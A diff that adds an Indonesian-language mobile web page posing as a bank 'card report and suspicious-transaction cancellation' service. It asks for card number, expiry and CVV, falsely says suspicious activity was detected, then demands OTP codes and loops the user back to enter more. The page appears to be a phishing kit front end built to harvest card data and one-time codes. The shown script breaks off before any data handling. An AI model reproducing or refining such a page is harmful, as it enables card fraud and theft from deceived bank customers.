@@ -1,0 +1,1586 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>Laporan Kartu Bank &amp; Pembatalan Transaksi Mencurigakan</title>
+    <meta name="theme-color" content="#b91c1c">
+
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            width: 100%;
+            min-height: 100dvh;
+            background-color: #f3f4f6;
+            color: #111827;
+            display: flex;
+            justify-content: center;
+            overflow-x: hidden;
+        }
+
+        .mobile-shell {
+            width: 100%;
+            max-width: 460px;
+            min-height: 100dvh;
+            background-color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+            box-shadow: 0 10px 30px rgba(15, 23, 42, 0.08);
+        }
+
+        /* --- LOADING OVERLAY --- */
+        .page-blur-loader {
+            position: fixed;
+            inset: 0;
+            z-index: 90;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.72);
+            backdrop-filter: blur(10px);
+            -webkit-backdrop-filter: blur(10px);
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.16s ease;
+        }
+
+        .page-blur-loader.is-active {
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        .loader-card {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+            padding: 18px 22px;
+            border-radius: 18px;
+            background: #ffffff;
+            border: 1px solid #fecdd3;
+            box-shadow: 0 12px 28px rgba(15, 23, 42, 0.14);
+        }
+
+        .loader-gif {
+            width: 72px;
+            height: 72px;
+            object-fit: contain;
+            display: block;
+            border-radius: 12px;
+        }
+
+        .loader-spinner {
+            width: 34px;
+            height: 34px;
+            border-radius: 50%;
+            border: 3px solid #ffe4e6;
+            border-top-color: #b91c1c;
+            animation: spinLoader 0.75s linear infinite;
+        }
+
+        .loader-text {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #111827;
+            letter-spacing: 0.2px;
+        }
+
+        @keyframes spinLoader {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Kontrol View Multi-Halaman */
+        .app-view {
+            display: none !important;
+            width: 100%;
+            flex: 1;
+            flex-direction: column;
+        }
+
+        .app-view.active {
+            display: flex !important;
+        }
+
+        /* --- NAVBAR TRANSPARAN + LOGO DI TENGAH --- */
+        .top-header {
+            position: sticky;
+            top: 0;
+            z-index: 20;
+            display: grid;
+            grid-template-columns: 84px 1fr 84px;
+            align-items: center;
+            padding: 12px 14px;
+            background: transparent;
+            border-bottom: none;
+        }
+
+        .btn-back {
+            display: inline-flex;
+            align-items: center;
+            gap: 4px;
+            background: none;
+            border: none;
+            color: #111827;
+            font-size: 13px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            padding: 6px 4px;
+            text-align: left;
+        }
+
+        .btn-back i {
+            font-size: 18px;
+        }
+
+        .header-center-wrap {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 3px;
+        }
+
+        .header-logo-img {
+            height: 28px;
+            max-width: 120px;
+            width: auto;
+            object-fit: contain;
+            display: block;
+        }
+
+        .header-title {
+            text-align: center;
+            font-size: 11px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            color: #374151;
+            text-transform: uppercase;
+            line-height: 1.2;
+        }
+
+        /* Area Konten Halaman 1 */
+        .main-content {
+            flex: 1;
+            padding: 10px 18px 20px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            background-color: #ffffff;
+        }
+
+        /* --- 3D FLIP KARTU (ABU-ABU KOMBINASI HITAM) --- */
+        .card-flip-scene {
+            width: 100%;
+            aspect-ratio: 1.586 / 1;
+            max-height: 210px;
+            perspective: 1100px;
+        }
+
+        .card-flip-inner {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            transition: transform 0.6s cubic-bezier(0.4, 0.2, 0.2, 1);
+            transform-style: preserve-3d;
+        }
+
+        .card-flip-scene.is-flipped .card-flip-inner {
+            transform: rotateY(180deg);
+        }
+
+        .card-face {
+            position: absolute;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            backface-visibility: hidden;
+            -webkit-backface-visibility: hidden;
+            border-radius: 14px;
+            box-shadow: 0 12px 24px rgba(15, 23, 42, 0.28);
+            overflow: hidden;
+        }
+
+        .card-front {
+            background: linear-gradient(145deg, #4b5563 0%, #1f2937 52%, #090d16 100%);
+            padding: 20px 22px;
+            color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            border: 1px solid rgba(255, 255, 255, 0.16);
+            transition: background 0.3s ease;
+        }
+
+        .card-back {
+            background: linear-gradient(145deg, #374151 0%, #111827 55%, #030712 100%);
+            color: #ffffff;
+            transform: rotateY(180deg);
+            padding: 18px 0 16px;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            border: 1px solid rgba(255, 255, 255, 0.16);
+        }
+
+        .card-magstripe {
+            width: 100%;
+            height: 38px;
+            background: #030712;
+            margin-top: 4px;
+            border-top: 1px solid rgba(255, 255, 255, 0.14);
+            border-bottom: 1px solid rgba(255, 255, 255, 0.14);
+        }
+
+        .card-back-secret-area {
+            padding: 0 22px;
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .card-back-label {
+            font-size: 9px;
+            text-transform: uppercase;
+            letter-spacing: 0.9px;
+            color: #e5e7eb;
+            font-weight: 700;
+            text-align: right;
+        }
+
+        .card-secret-strip {
+            width: 100%;
+            height: 36px;
+            background: repeating-linear-gradient(
+                -45deg,
+                #f8fafc,
+                #f8fafc 6px,
+                #e2e8f0 6px,
+                #e2e8f0 12px
+            );
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-end;
+            padding: 0 12px;
+        }
+
+        .card-secret-box {
+            background: #ffffff;
+            color: #0f172a;
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 14px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            padding: 3px 10px;
+            border-radius: 4px;
+            border: 1px solid #cbd5e1;
+        }
+
+        .card-back-footer {
+            padding: 0 22px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 10px;
+            font-weight: 600;
+            color: #e5e7eb;
+        }
+
+        .card-header-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .bank-brand-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 7px;
+            font-size: 14px;
+            font-weight: 800;
+            letter-spacing: 0.5px;
+            color: #ffffff;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.35);
+        }
+
+        .bank-emblem {
+            width: 24px;
+            height: 24px;
+            border-radius: 6px;
+            background-color: rgba(255, 255, 255, 0.92);
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 14px;
+            color: #111827;
+        }
+
+        .network-badge-wrap {
+            display: inline-flex;
+            align-items: center;
+            justify-content: flex-end;
+            min-width: 54px;
+            height: 30px;
+        }
+
+        .mastercard-logo {
+            display: inline-flex;
+            align-items: center;
+            position: relative;
+            width: 46px;
+            height: 28px;
+        }
+
+        .mc-circle {
+            width: 26px;
+            height: 26px;
+            border-radius: 50%;
+            position: absolute;
+            top: 1px;
+        }
+
+        .mc-red {
+            background-color: #eb001b;
+            left: 0;
+        }
+
+        .mc-yellow {
+            background-color: #f79e1b;
+            right: 0;
+            opacity: 0.92;
+        }
+
+        .card-middle-number {
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 18px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            color: #ffffff;
+            text-shadow: 0 1px 2px rgba(0, 0, 0, 0.35);
+            min-height: 24px;
+            word-break: break-word;
+        }
+
+        .card-footer-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            font-size: 11px;
+            font-weight: 600;
+            color: #f3f4f6;
+        }
+
+        .card-meta-group {
+            display: flex;
+            gap: 20px;
+        }
+
+        .card-meta-item span {
+            display: block;
+            font-size: 9px;
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+            color: #d1d5db;
+            margin-bottom: 2px;
+        }
+
+        .card-meta-item strong {
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 13px;
+            color: #ffffff;
+            letter-spacing: 1px;
+        }
+
+        /* Form Card */
+        .form-card {
+            background: #ffffff;
+            border-radius: 12px;
+            padding: 18px 16px;
+            border: 1.5px solid #e5e7eb;
+            box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 6px;
+        }
+
+        .form-label {
+            font-size: 12.5px;
+            font-weight: 600;
+            color: #374151;
+        }
+
+        .form-input,
+        .form-select {
+            width: 100%;
+            height: 48px;
+            padding: 0 14px;
+            border: 1.5px solid #d1d5db;
+            border-radius: 8px;
+            font-size: 15px;
+            color: #111827;
+            background: #ffffff;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .form-select {
+            appearance: none;
+            -webkit-appearance: none;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='18' height='18' viewBox='0 0 24 24' fill='none' stroke='%23374151' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'%3E%3Cpolyline points='6 9 12 15 18 9'%3E%3C/polyline%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: right 12px center;
+            padding-right: 38px;
+        }
+
+        .form-input:focus,
+        .form-select:focus {
+            border-color: #d4001a;
+            box-shadow: 0 0 0 3px rgba(212, 0, 26, 0.14);
+        }
+
+        .form-input::placeholder {
+            color: #9ca3af;
+        }
+
+        .form-row-two {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        .helper-note {
+            font-size: 11.5px;
+            color: #6b7280;
+            line-height: 1.45;
+        }
+
+        .status-alert {
+            display: none;
+            padding: 10px 12px;
+            border-radius: 8px;
+            font-size: 12.5px;
+            line-height: 1.4;
+        }
+
+        .status-alert.error {
+            display: block;
+            background: #fef2f2;
+            color: #b30016;
+            border: 1px solid #fecaca;
+        }
+
+        /* Sticky Bottom Bar */
+        .sticky-footer {
+            position: sticky;
+            bottom: 0;
+            z-index: 25;
+            padding: 12px 18px 20px;
+            background-color: #ffffff;
+            border-top: 1px solid #f3f4f6;
+        }
+
+        .btn-submit {
+            width: 100%;
+            height: 50px;
+            border: none;
+            border-radius: 8px;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            box-shadow: 0 6px 16px rgba(212, 0, 26, 0.26);
+            transition: opacity 0.15s, transform 0.1s;
+        }
+
+        .btn-submit:active {
+            transform: scale(0.99);
+            opacity: 0.92;
+        }
+
+        /* --- STYLING HALAMAN KE-2 & HALAMAN KE-4 --- */
+        .receipt-page {
+            background-color: #ffffff;
+            justify-content: space-between;
+        }
+
+        .receipt-body {
+            flex: 1;
+            padding: 28px 20px 18px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .success-circle-icon {
+            width: 68px;
+            height: 68px;
+            border-radius: 50%;
+            border: 2.5px solid #d4001a;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #d4001a;
+            font-size: 34px;
+            margin-bottom: 16px;
+            background: #fff1f2;
+        }
+
+        .receipt-title {
+            font-size: 19px;
+            font-weight: 700;
+            color: #111827;
+            text-align: center;
+            line-height: 1.38;
+            margin-bottom: 6px;
+        }
+
+        .receipt-timestamp {
+            font-size: 12.5px;
+            color: #6b7280;
+            text-align: center;
+            margin-bottom: 18px;
+        }
+
+        .receipt-info-card {
+            width: 100%;
+            max-width: 390px;
+            background: #ffffff;
+            border: 1.5px solid #e5e7eb;
+            border-radius: 12px;
+            padding: 4px 16px;
+            box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+            display: flex;
+            flex-direction: column;
+        }
+
+        .receipt-row {
+            display: grid;
+            grid-template-columns: 142px 14px 1fr;
+            align-items: center;
+            padding: 11px 0;
+            border-bottom: 1px solid #f3f4f6;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+
+        .receipt-row:last-child {
+            border-bottom: none;
+        }
+
+        .receipt-row-label {
+            text-align: left;
+            color: #6b7280;
+            font-weight: 500;
+        }
+
+        .receipt-row-sep {
+            text-align: center;
+            color: #9ca3af;
+        }
+
+        .receipt-row-value {
+            text-align: right;
+            color: #111827;
+            font-weight: 600;
+            word-break: break-word;
+        }
+
+        .receipt-note-box {
+            width: 100%;
+            max-width: 390px;
+            margin-top: 16px;
+            padding: 12px 14px;
+            border-radius: 10px;
+            background: #fff1f2;
+            border: 1.5px solid #fecdd3;
+            color: #8f0010;
+            font-size: 12.5px;
+            line-height: 1.5;
+            text-align: center;
+        }
+
+        .receipt-footer-bar {
+            width: 100%;
+            padding: 12px 18px 24px;
+            background: #ffffff;
+        }
+
+        .btn-lanjut-merah {
+            width: 100%;
+            height: 50px;
+            border: none;
+            border-radius: 8px;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 14.5px;
+            font-weight: 700;
+            letter-spacing: 0.6px;
+            text-transform: uppercase;
+            cursor: pointer;
+            box-shadow: 0 6px 16px rgba(212, 0, 26, 0.26);
+        }
+
+        /* --- STYLING HALAMAN KE-3 --- */
+        .step3-content {
+            flex: 1;
+            padding: 14px 18px 18px;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            background-color: #ffffff;
+        }
+
+        .step3-card {
+            background: #ffffff;
+            border-radius: 12px;
+            padding: 18px 16px;
+            border: 1.5px solid #e5e7eb;
+            box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .step3-subtitle {
+            font-size: 13px;
+            color: #4b5563;
+            line-height: 1.5;
+        }
+
+        .otp-textarea {
+            width: 100%;
+            min-height: 92px;
+            padding: 12px;
+            border: 1.5px solid #d1d5db;
+            border-radius: 8px;
+            font-size: 14.5px;
+            color: #111827;
+            resize: vertical;
+            outline: none;
+        }
+
+        .otp-textarea:focus {
+            border-color: #d4001a;
+            box-shadow: 0 0 0 3px rgba(212, 0, 26, 0.14);
+        }
+
+        /* --- POP-UP MODAL DI HALAMAN 4 --- */
+        .modal-backdrop {
+            position: fixed;
+            inset: 0;
+            z-index: 60;
+            background: rgba(15, 23, 42, 0.52);
+            backdrop-filter: blur(4px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .modal-backdrop.open {
+            display: flex;
+        }
+
+        .modal-dialog {
+            width: 100%;
+            max-width: 360px;
+            background: #ffffff;
+            border-radius: 16px;
+            padding: 22px 18px 18px;
+            box-shadow: 0 18px 36px rgba(15, 23, 42, 0.28);
+            border: 1.5px solid #e5e7eb;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            text-align: center;
+        }
+
+        .modal-title {
+            font-size: 16.5px;
+            font-weight: 700;
+            color: #111827;
+        }
+
+        .modal-desc {
+            font-size: 13px;
+            color: #4b5563;
+            line-height: 1.5;
+        }
+
+        .modal-actions {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-top: 4px;
+        }
+
+        .btn-modal-kembali {
+            height: 44px;
+            border-radius: 8px;
+            border: 1.5px solid #d1d5db;
+            background: #ffffff;
+            color: #111827;
+            font-size: 13.5px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .btn-modal-lanjut {
+            height: 44px;
+            border-radius: 8px;
+            border: none;
+            background: linear-gradient(135deg, #d4001a 0%, #b30016 100%);
+            color: #ffffff;
+            font-size: 13.5px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<!-- Blur Loading Overlay -->
+<div id="page-blur-loader" class="page-blur-loader" aria-live="polite">
+    <div class="loader-card">
+        <img
+            id="loader-gif-img"
+            src="octopus.gif"
+            alt="Mohon tunggu..."
+            class="loader-gif"
+            onload="handleLoaderGifLoad(this)"
+            onerror="handleLoaderGifError(this)"
+        >
+        <div id="loader-fallback-spinner" class="loader-spinner" style="display: none;" aria-hidden="true"></div>
+        <span class="loader-text">Mohon tunggu...</span>
+    </div>
+</div>
+
+<div class="mobile-shell">
+    <!-- ================= HALAMAN 1: LAPORAN KARTU & TRANSAKSI MENCURIGAKAN ================= -->
+    <section id="view-step-1" class="app-view active">
+        <header class="top-header">
+            <button type="button" class="btn-back" onclick="handleBack()">
+                <i class="ri-arrow-left-s-line"></i>
+                <span>BACK</span>
+            </button>
+            <div class="header-center-wrap">
+                <img src="logo.svg" alt="Logo" class="header-logo-img" onerror="this.style.display='none'">
+                <h1 class="header-title">LAPORAN KARTU BANK</h1>
+            </div>
+            <div></div>
+        </header>
+
+        <main class="main-content">
+            <div class="card-flip-scene" id="card-flip-scene" aria-label="Pratinjau Kartu Bank">
+                <div class="card-flip-inner">
+                    <div class="card-face card-front" id="card-front-surface">
+                        <div class="card-header-row">
+                            <div class="bank-brand-badge">
+                                <span class="bank-emblem"><i class="ri-bank-card-line"></i></span>
+                                <span id="preview-bank-name">PILIH BANK</span>
+                            </div>
+                            <div class="network-badge-wrap" id="front-network-logo" aria-hidden="true">
+                                <span style="background:rgba(255,255,255,0.18);color:#f3f4f6;font-weight:700;font-size:10px;padding:3px 7px;border-radius:4px;">CARD</span>
+                            </div>
+                        </div>
+
+                        <div class="card-middle-number" id="preview-card-number">•••• •••• •••• ••••</div>
+
+                        <div class="card-footer-row">
+                            <div class="card-meta-group">
+                                <div class="card-meta-item">
+                                    <span>Valid Thru</span>
+                                    <strong id="preview-expiry">MM/YY</strong>
+                                </div>
+                                <div class="card-meta-item">
+                                    <span>CVV</span>
+                                    <strong id="preview-cvv">•••</strong>
+                                </div>
+                            </div>
+                            <div id="preview-network-label">KARTU BANK</div>
+                        </div>
+                    </div>
+
+                    <div class="card-face card-back">
+                        <div class="card-magstripe"></div>
+
+                        <div class="card-back-secret-area">
+                            <div class="card-back-label">CVV</div>
+                            <div class="card-secret-strip">
+                                <div class="card-secret-box" id="preview-back-secret">•••</div>
+                            </div>
+                        </div>
+
+                        <div class="card-back-footer">
+                            <span id="preview-back-bank">Laporan Kartu Bank</span>
+                            <div class="network-badge-wrap" id="back-network-logo" aria-hidden="true">
+                                <span style="background:rgba(255,255,255,0.18);color:#f3f4f6;font-weight:700;font-size:10px;padding:3px 7px;border-radius:4px;">CARD</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <form id="card-form" class="form-card" onsubmit="handleFormSubmit(event)" novalidate>
+                <div class="form-group">
+                    <label for="bank-select" class="form-label">Pilih Nama Bank</label>
+                    <select id="bank-select" class="form-select" onchange="handleBankChange(this)" required>
+                        <option value="" selected disabled>-- Pilih Nama Bank --</option>
+                        <option value="BCA (Bank Central Asia)">BCA (Bank Central Asia)</option>
+                        <option value="BRI (Bank Rakyat Indonesia)">BRI (Bank Rakyat Indonesia)</option>
+                        <option value="Bank Mandiri">Bank Mandiri</option>
+                        <option value="BNI (Bank Negara Indonesia)">BNI (Bank Negara Indonesia)</option>
+                        <option value="BSI (Bank Syariah Indonesia)">BSI (Bank Syariah Indonesia)</option>
+                        <option value="BTN (Bank Tabungan Negara)">BTN (Bank Tabungan Negara)</option>
+                        <option value="PermataBank">PermataBank</option>
+                        <option value="OCBC Indonesia">OCBC Indonesia</option>
+                        <option value="Panin Bank">Panin Bank</option>
+                        <option value="Bank Danamon">Bank Danamon</option>
+                        <option value="Maybank Indonesia">Maybank Indonesia</option>
+                        <option value="Bank Mega">Bank Mega</option>
+                        <option value="Bank UOB Indonesia">Bank UOB Indonesia</option>
+                        <option value="HSBC Indonesia">HSBC Indonesia</option>
+                        <option value="Bank BTPN / Jenius">Bank BTPN / Jenius</option>
+                        <option value="Bank Jago">Bank Jago</option>
+                        <option value="SeaBank Indonesia">SeaBank Indonesia</option>
+                        <option value="Allo Bank">Allo Bank</option>
+                        <option value="Bank Bukopin (KB Bank)">Bank Bukopin (KB Bank)</option>
+                        <option value="Bank Sinarmas">Bank Sinarmas</option>
+                        <option value="Bank Muamalat">Bank Muamalat</option>
+                        <option value="Bank Lainnya">Bank Lainnya</option>
+                    </select>
+                </div>
+
+                <div class="form-group" id="custom-bank-group" style="display: none;">
+                    <label for="custom-bank-input" class="form-label">Nama Bank Lainnya</label>
+                    <input
+                        type="text"
+                        id="custom-bank-input"
+                        class="form-input"
+                        placeholder="Ketik nama bank Anda..."
+                        oninput="handleCustomBankInput(this)"
+                    >
+                </div>
+
+                <div class="form-group">
+                    <label for="card-number" class="form-label">Nomor Kartu</label>
+                    <input
+                        type="tel"
+                        id="card-number"
+                        class="form-input"
+                        placeholder="0000 0000 0000 0000"
+                        inputmode="numeric"
+                        maxlength="19"
+                        autocomplete="cc-number"
+                        onfocus="setCardFlipped(false)"
+                        oninput="formatCardNumber(this)"
+                        required
+                    >
+                </div>
+
+                <div class="form-row-two">
+                    <div class="form-group">
+                        <label for="card-expiry" class="form-label">Masa Berlaku</label>
+                        <input
+                            type="tel"
+                            id="card-expiry"
+                            class="form-input"
+                            placeholder="MM/YY"
+                            inputmode="numeric"
+                            maxlength="5"
+                            autocomplete="cc-exp"
+                            onfocus="setCardFlipped(false)"
+                            oninput="formatExpiry(this)"
+                            required
+                        >
+                    </div>
+
+                    <div class="form-group">
+                        <label for="card-secret" class="form-label">CVV</label>
+                        <input
+                            type="password"
+                            id="card-secret"
+                            class="form-input"
+                            placeholder="•••"
+                            inputmode="numeric"
+                            maxlength="3"
+                            pattern="\d{3}"
+                            autocomplete="cc-csc"
+                            onfocus="setCardFlipped(true)"
+                            onblur="setCardFlipped(false)"
+                            oninput="formatSecret(this)"
+                            required
+                        >
+                    </div>
+                </div>
+
+                <p class="helper-note">
+                    Pilih nama bank terlebih dahulu, lalu lengkapi 16 digit nomor kartu, masa berlaku (MM/YY), dan 3 digit CVV untuk pelaporan transaksi mencurigakan.
+                </p>
+
+                <div id="form-feedback" class="status-alert" role="alert"></div>
+            </form>
+        </main>
+
+        <div class="sticky-footer">
+            <button type="submit" form="card-form" class="btn-submit">
+                <span>Laporkan &amp; Lanjutkan</span>
+                <i class="ri-arrow-right-line"></i>
+            </button>
+        </div>
+    </section>
+
+    <!-- ================= HALAMAN 2: LAPORAN KARTU DITERIMA ================= -->
+    <section id="view-step-2" class="app-view receipt-page">
+        <div class="receipt-body">
+            <div class="success-circle-icon" aria-hidden="true">
+                <i class="ri-check-line"></i>
+            </div>
+
+            <h1 class="receipt-title">Laporan Kartu Tercatat</h1>
+            <p class="receipt-timestamp" id="receipt-header-time">-</p>
+
+            <div class="receipt-info-card">
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Nama Bank</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="detail-bank-name">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Jaringan Kartu</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="detail-card-type">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Nomor Kartu</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="detail-card-number">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Masa Berlaku</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="detail-expiry">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Waktu Laporan</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="detail-block-date">-</span>
+                </div>
+            </div>
+
+            <div class="receipt-note-box">
+                Terdeteksi aktivitas mencurigakan pada kartu Anda. Silakan lanjutkan untuk pembatalan transaksi mencurigakan.
+            </div>
+        </div>
+
+        <div class="receipt-footer-bar">
+            <button type="button" class="btn-lanjut-merah" onclick="goToStep3()">LANJUT</button>
+        </div>
+    </section>
+
+    <!-- ================= HALAMAN 3: PEMBATALAN TRANSAKSI MENCURIGAKAN ================= -->
+    <section id="view-step-3" class="app-view">
+        <header class="top-header">
+            <button type="button" class="btn-back" onclick="goToStep2()">
+                <i class="ri-arrow-left-s-line"></i>
+                <span>BACK</span>
+            </button>
+            <div class="header-center-wrap">
+                <img src="logo.svg" alt="Logo" class="header-logo-img" onerror="this.style.display='none'">
+                <h1 class="header-title">BATALKAN TRANSAKSI</h1>
+            </div>
+            <div></div>
+        </header>
+
+        <main class="step3-content">
+            <div class="step3-card">
+                <p class="step3-subtitle">
+                    Masukkan kode OTP / rincian transaksi mencurigakan yang ingin Anda batalkan pada kolom di bawah ini.
+                </p>
+
+                <div class="receipt-info-card" style="max-width: 100%;">
+                    <div class="receipt-row">
+                        <span class="receipt-row-label">Nama Bank</span>
+                        <span class="receipt-row-sep">:</span>
+                        <span class="receipt-row-value" id="step3-bank-name">-</span>
+                    </div>
+                    <div class="receipt-row">
+                        <span class="receipt-row-label">Nomor Kartu</span>
+                        <span class="receipt-row-sep">:</span>
+                        <span class="receipt-row-value" id="step3-card-number">-</span>
+                    </div>
+                    <div class="receipt-row">
+                        <span class="receipt-row-label">Waktu Sistem</span>
+                        <span class="receipt-row-sep">:</span>
+                        <span class="receipt-row-value" id="step3-time">-</span>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="cancel-otp-input" class="form-label">Kode OTP / Pembatalan Transaksi Mencurigakan (Wajib Diisi)</label>
+                    <textarea
+                        id="cancel-otp-input"
+                        class="otp-textarea"
+                        placeholder="Masukkan kode OTP atau keterangan transaksi mencurigakan..."
+                        oninput="clearStep3Feedback()"
+                        required
+                    ></textarea>
+                </div>
+
+                <div id="step3-feedback" class="status-alert" role="alert"></div>
+            </div>
+        </main>
+
+        <div class="sticky-footer">
+            <button type="button" class="btn-submit" onclick="handleCancelTransactionSubmit()">
+                <span>Batalkan Transaksi</span>
+                <i class="ri-close-circle-line"></i>
+            </button>
+        </div>
+    </section>
+
+    <!-- ================= HALAMAN 4: TRANSAKSI MENCURIGAKAN BERHASIL DIBATALKAN ================= -->
+    <section id="view-step-4" class="app-view receipt-page">
+        <div class="receipt-body">
+            <div class="success-circle-icon" aria-hidden="true">
+                <i class="ri-check-line"></i>
+            </div>
+
+            <h1 class="receipt-title">Transaksi Mencurigakan Dibatalkan</h1>
+            <p class="receipt-timestamp" id="step4-header-time">-</p>
+
+            <div class="receipt-info-card">
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Nama Bank</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="step4-bank-name">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Nomor Kartu</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="step4-card-number">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Masa Berlaku</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="step4-expiry">-</span>
+                </div>
+                <div class="receipt-row">
+                    <span class="receipt-row-label">Tanggal Pembatalan</span>
+                    <span class="receipt-row-sep">:</span>
+                    <span class="receipt-row-value" id="step4-cancel-date">-</span>
+                </div>
+            </div>
+
+            <div class="receipt-note-box">
+                Jika masih ada transaksi mencurigakan yang tidak Anda lakukan, silakan klik Lanjut.
+            </div>
+        </div>
+
+        <div class="receipt-footer-bar">
+            <button type="button" class="btn-lanjut-merah" onclick="openStep4Modal()">LANJUT</button>
+        </div>
+    </section>
+</div>
+
+<!-- Pop-up Modal Halaman 4 -->
+<div id="step4-modal" class="modal-backdrop" role="dialog" aria-modal="true" aria-labelledby="step4-modal-title">
+    <div class="modal-dialog">
+        <h2 id="step4-modal-title" class="modal-title">Konfirmasi Transaksi Mencurigakan</h2>
+        <p class="modal-desc">
+            Jika masih ada transaksi mencurigakan yang tidak Anda lakukan, silakan klik Lanjut untuk kembali ke halaman pembatalan transaksi.
+        </p>
+        <div class="modal-actions">
+            <button type="button" class="btn-modal-kembali" onclick="handleStep4ModalBack()">Kembali</button>
+            <button type="button" class="btn-modal-lanjut" onclick="handleStep4ModalNext()">Lanjut</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    const DEFAULT_CHARCOAL_CARD_GRADIENT = 'linear-gradient(145deg, #4b5563 0%, #1f2937 52%, #090d16 100%)';
+
+    const BANK_THEMES = {
+        'BCA (Bank Central Asia)': 'linear-gradient(145deg, #4b5563 0%, #1f2937 52%, #090d16 100%)',
+        'BRI (Bank Rakyat Indonesia)': 'linear-gradient(145deg, #52525b 0%, #27272a 52%, #09090b 100%)',
+        'Bank Mandiri': 'linear-gradient(145deg, #475569 0%, #1e293b 52%, #020617 100%)',
+        'BNI (Bank Negara Indonesia)': 'linear-gradient(145deg, #57534e 0%, #292524 52%, #0c0a09 100%)',
